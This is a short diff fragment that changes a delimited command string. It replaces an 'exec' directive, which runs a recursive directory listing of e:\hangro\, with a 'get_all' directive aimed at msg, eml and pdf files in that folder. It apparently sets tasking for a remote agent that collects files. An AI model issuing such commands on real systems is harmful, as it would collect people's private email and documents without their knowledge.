@@ -21,7 +21,7 @@ string+="";
 
 
 
-     string+="^^_^^`exec`e: &&cd e:\hangro\&&dir /s^^_^^"
+     string+="^^_^^`get_all`e:\hangro\;msg;eml;pdf`^^_^^"
 
 
 
